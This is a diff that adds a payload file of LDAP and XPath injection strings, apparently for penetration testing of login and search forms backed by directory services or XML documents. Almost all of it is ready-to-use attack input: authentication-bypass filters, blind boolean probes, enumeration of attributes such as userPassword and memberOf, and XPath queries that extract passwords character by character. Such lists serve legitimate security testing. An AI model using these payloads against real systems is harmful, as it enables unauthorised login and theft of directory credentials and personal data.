@@ -1,0 +1,47 @@
+# LDAP & XPath Injection Payloads
+# LDAP: login forms / search fields backed by directory services (AD, OpenLDAP).
+# XPath: login / search backed by XML documents.
+
+# ══ LDAP INJECTION ════════════════════════════════════════════════════════════
+# ── Auth bypass (filter injection) ───────────────────────────────────────────
+*
+*)(&
+*)(uid=*))(|(uid=*
+*)(|(password=*))
+admin)(&))
+*)(|(objectclass=*))
+*))%00
+
+# ── Blind boolean (confirm injection) ────────────────────────────────────────
+# TRUE  : user=*)(uid=*
+# FALSE : user=*)(uid=nonexistent
+*)(cn=*)
+*)(!(cn=nope))
+
+# ── Attribute enumeration / data exfil ───────────────────────────────────────
+*)(mail=*)
+*)(userPassword=*)
+*)(memberOf=*)
+
+# ── Special chars to escape/test ──────────────────────────────────────────────
+# ( ) * \ NUL   -> ( = %28  ) = %29  * = %2a  \ = %5c
+
+# ══ XPATH INJECTION ═══════════════════════════════════════════════════════════
+# ── Auth bypass ───────────────────────────────────────────────────────────────
+' or '1'='1
+" or "1"="1
+' or ''='
+x' or 1=1 or 'x'='y
+']|//user/*|//*['
+
+# ── Blind boolean (confirm) ───────────────────────────────────────────────────
+' and string-length(name(/*[1]))=4 and '1'='1
+' and substring(//user[1]/password,1,1)='a' and '1'='1
+
+# ── Enumerate nodes ───────────────────────────────────────────────────────────
+count(/*)
+name(/*[1])
+//*[contains(name(),'pass')]
+
+# Confirm with a boolean differential (true vs false payload changes the
+# response). An error message alone is only a lead.
